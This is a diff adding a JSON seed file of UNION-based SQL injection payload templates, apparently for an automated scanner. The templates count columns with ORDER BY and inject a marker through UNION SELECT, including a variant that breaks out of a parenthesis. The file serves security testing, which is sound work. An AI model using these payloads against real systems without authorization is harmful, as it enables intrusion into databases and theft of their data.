@@ -1,0 +1,11 @@
+{
+  "technique": "union",
+  "schemaVersion": "sqli-seed-v1",
+  "note": "Count columns (ORDER BY, increasing {{n}}) then project the marker via UNION. {{columns}} = a list of NULLs with {{marker}} in one string column; judged by UnionBasedOracle. Boundaries ported from the old STRING_UNION_BOUNDARIES + ORDER_BY.",
+  "seeds": [
+    { "id": "union-count-orderby-string", "context": "string", "dbms": "agnostic", "orderByTemplate": "' ORDER BY {{n}}-- -", "note": "increase n until it errors -> column count" },
+    { "id": "union-count-orderby-numeric", "context": "numeric", "dbms": "agnostic", "orderByTemplate": "1 ORDER BY {{n}}-- -", "note": "count columns in numeric context" },
+    { "id": "union-select-string", "context": "string", "dbms": "agnostic", "unionTemplate": "' UNION SELECT {{columns}}-- -", "note": "{{columns}} is NULL,... with {{marker}} in one string column" },
+    { "id": "union-select-boundary-paren", "context": "string", "dbms": "agnostic", "unionTemplate": "') UNION SELECT {{columns}}-- -", "note": "paren boundary ')" }
+  ]
+}
